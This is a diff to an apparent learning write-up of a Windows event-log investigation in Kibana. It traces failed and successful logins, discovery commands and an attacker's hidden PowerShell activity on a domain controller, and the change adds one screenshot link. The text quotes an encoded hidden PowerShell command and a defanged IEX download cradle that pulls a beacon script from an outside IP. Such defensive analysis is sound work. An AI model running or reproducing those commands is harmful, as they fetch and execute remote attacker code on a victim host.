@@ -28,6 +28,7 @@ I then looked at the “failed logins 4625” events and seen that there was one
 I next looked at “succesful login 4624” events and saw two. I kept going with the DC01 login and saw that the same IP address had successfully login at “June 17th 9:15 am” on the “Irwin.t” account. I looked at other event codes that the DC01 had after 9:15 am and saw “process creation 4688” events. Inside the events there was few discovery commands ran such as “Whoami”, “net usr/domain”, “nltest /dclist:corp.local” and “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “
 
 ![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/e5a40d73fdcb50dfa7eb54d9e96ec67acee706d9/image7.png)
+![image alt](https://github.com/SavonMasters/Windows-Kibana-log-investigation/blob/86fa7f3186e4b9d54a272be35d7b62bb4d985566/image8.png)
 I afterwards looked for the “powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0AA== “ command and was educated that is used to launch powershell with no user, hide the window and encode the data in Base64. The tool cyberchef decoded the message and presented to the screen it said “Iex(New object”.  
 The attacker commanded that the system connect back to his IP address by using the command input “ Creating Scriptblock text: IEX (New-Object Net.WebClient).DownloadString('hxxp://203(.)0(.)113(.)77/u/beacon(.)ps1”. 
 
